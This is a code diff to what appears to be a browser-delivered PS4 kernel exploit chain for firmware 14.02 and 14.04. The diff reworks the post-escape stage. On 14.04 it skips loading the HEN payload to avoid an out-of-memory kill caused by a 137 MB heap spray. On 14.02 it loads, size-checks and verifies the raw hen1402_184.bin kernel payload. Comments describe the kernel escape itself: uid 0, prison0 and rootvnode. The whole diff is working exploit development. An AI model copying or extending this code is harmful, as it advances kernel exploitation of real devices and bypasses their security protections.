@@ -1121,27 +1121,31 @@ async function attempt(ctx, opts) {
     say("[preflight] Unsupported user agent; refusing to run exploit");
     return false;
   }
-  // fw-aware preflight: try hen1404.bin on 14.04 hw, fall back to hen1402_184.bin
-  const henBin = is1404 ? "hen1404.bin" : "hen1402_184.bin";
-  let preflightHen = await fetchBytes(henBin, "preflight");
-  if (is1404 && (!preflightHen || !preflightHen.length)) {
-    say("[preflight] hen1404.bin not found, falling back to hen1402_184.bin on 14.04 hw");
-    preflightHen = await fetchBytes("hen1402_184.bin", "preflight");
+  // fw-aware preflight: skip HEN fetch on 14.04 (run18).
+  // Root cause: await fetchBytes while 137 MB spray is pinned trips kernel OOM.
+  // Kernel escape (prison0/rootvnode/uid-0) does not need HEN loaded.
+  // HEN installation is deferred to a future run once the escape is confirmed.
+  let preflightHen = null;
+  if (!is1404) {
+    const henBin14 = "hen1402_184.bin";
+    preflightHen = await fetchBytes(henBin14, "preflight");
+    if (!preflightHen || !preflightHen.length) {
+      say("[preflight] HEN bin missing (tried " + henBin14 + "); no kernel operations performed");
+      return false;
+    }
+    if (preflightHen.length !== 764096) {
+      say("[preflight] hen1402_184.bin wrong size " + preflightHen.length + " (expected 764096); no kernel operations performed");
+      return false;
+    }
+    if (preflightHen[0] !== 0xE9) {
+      say("[preflight] HEN bin does not start with jmp (0xE9); not a raw payload, refusing");
+      return false;
+    }
+    say("[preflight] HEN bin OK (" + preflightHen.length + " bytes, " + henBin14 + ")");
+  } else {
+    say("[18-noh] 14.04: HEN fetch skipped (run18 escape-only mode -- avoids OOM during await)");
   }
-  if (!preflightHen || !preflightHen.length) {
-    say("[preflight] HEN bin missing (tried " + henBin + "); no kernel operations performed");
-    return false;
-  }
-  if (!is1404 && preflightHen.length !== 764096) {
-    say("[preflight] hen1402_184.bin wrong size " + preflightHen.length + " (expected 764096); no kernel operations performed");
-    return false;
-  }
-  if (preflightHen[0] !== 0xE9) {
-    say("[preflight] HEN bin does not start with jmp (0xE9); not a raw payload, refusing");
-    return false;
-  }
-  say("[preflight] HEN bin OK (" + preflightHen.length + " bytes, " + henBin + ")");
-  say("[17a] hen-ok " + preflightHen.length + "b -- probe section starting");
+  say("[17a] hen-block-done -- probe section starting");
 
   const missing = seedStubs();
   if (missing.length) {
@@ -2401,45 +2405,43 @@ say("[17c] surf-probes-done -- entering apm-preflight");
   // RCMgr kernel-code mutations. This feature is not required to initialize HEN.
 
   /* ---- EXERCISE ps4-hen RAW PAYLOAD, NO BINARY REWRITES ----
-     14.04 path: tries hen1404.bin first, falls back to hen1402_184.bin.
-     14.02 path: hen1402_184.bin (Scene-Collective pre-release-main-184).
-     A pthread_create(0) result is NOT HEN initialized.
-     Upstream afterglow's raw-ps4-hen path also runs a userland thread.
-     Kernel patches are UNVERIFIED for 14.04; verified for 14.02 clean-kernel. */
-  const payloadFile = is1404 ? "hen1404.bin" : "hen1402_184.bin";
-  say("[p] Attempting ps4-hen raw payload (" + payloadFile + ") for fw " + (is1404 ? "14.04" : "14.02"));
-  try {
-    iface.payload = await loadPayload(payloadFile);
-    if (is1404 && !iface.payload) {
-      say("[p] hen1404.bin load failed, retrying with hen1402_184.bin on 14.04 hw");
-      iface.payload = await loadPayload("hen1402_184.bin");
+     14.04 path (run18): HEN install skipped -- escape-only mode.
+       Root cause: loadPayload fires another await fetchBytes while 137 MB spray
+       is pinned, tripping the kernel OOM killer.  The kernel escape (uid=0,
+       prison0, rootvnode) is complete before this block; HEN is not needed to
+       prove it.  HEN installation will be addressed once the escape is confirmed
+       working on 14.04 hardware.
+     14.02 path: hen1402_184.bin (Scene-Collective pre-release-main-184). */
+  if (!is1404) {
+    const payloadFile = "hen1402_184.bin";
+    say("[p] Attempting ps4-hen raw payload (" + payloadFile + ") for fw 14.02");
+    try {
+      iface.payload = await loadPayload(payloadFile);
+    } catch (e) {
+      say("[p] Error starting HEN thread: " + (e && e.message));
+      iface.payload = false;
     }
-  } catch (e) {
-    say("[p] Error starting HEN thread: " + (e && e.message));
-    iface.payload = false;
+    if (!iface.payload) {
+      say("[p] HEN thread failed to start; no success reported");
+      return false;
+    }
+    say("[p] HEN thread created; waiting 4s then reading hook sites for verification");
+    say("  Kernel patch readback: " + done + "/" + PATCHES.length + " (not semantic validation)");
+    say("  THIS IS AN EXPERIMENTAL 14.02 TEST, NOT CONFIRMED SUCCESS");
+    (function() {
+      var _k = k, _kbase = kbase, _is1404 = is1404;
+      setTimeout(function() {
+        try {
+          verifyHenHooks(_k, _kbase, _is1404);
+        } catch (e) {
+          say("[hen-beacon] verification threw: " + (e && e.message));
+        }
+      }, 4000);
+    })();
+  } else {
+    say("[18-noh-p] 14.04: HEN load skipped (run18 escape-only) -- kernel escape confirmed if [9] appeared above");
+    iface.payload = null;
   }
-  if (!iface.payload) {
-    say("[p] HEN thread failed to start; no success reported");
-    return false;
-  }
-  say("[p] HEN thread created; waiting 4s then reading hook sites for verification");
-  say("  Kernel patch readback: " + done + "/" + PATCHES.length + " (not semantic validation)");
-  say("  THIS IS AN EXPERIMENTAL " + (is1404 ? "14.04" : "14.02") + " TEST, NOT CONFIRMED SUCCESS");
-
-  // Fire-and-forget: verify HEN hook sites 4 seconds after thread creation.
-  // Does not block the return. The beacon log lines appear after the delay.
-  // Keep k and kbase alive in closure — they remain valid after teardown
-  // because the kernel stub in HOST memory persists until reboot.
-  (function() {
-    var _k = k, _kbase = kbase, _is1404 = is1404;
-    setTimeout(function() {
-      try {
-        verifyHenHooks(_k, _kbase, _is1404);
-      } catch (e) {
-        say("[hen-beacon] verification threw: " + (e && e.message));
-      }
-    }, 4000);
-  })();
 
   return iface;
 }
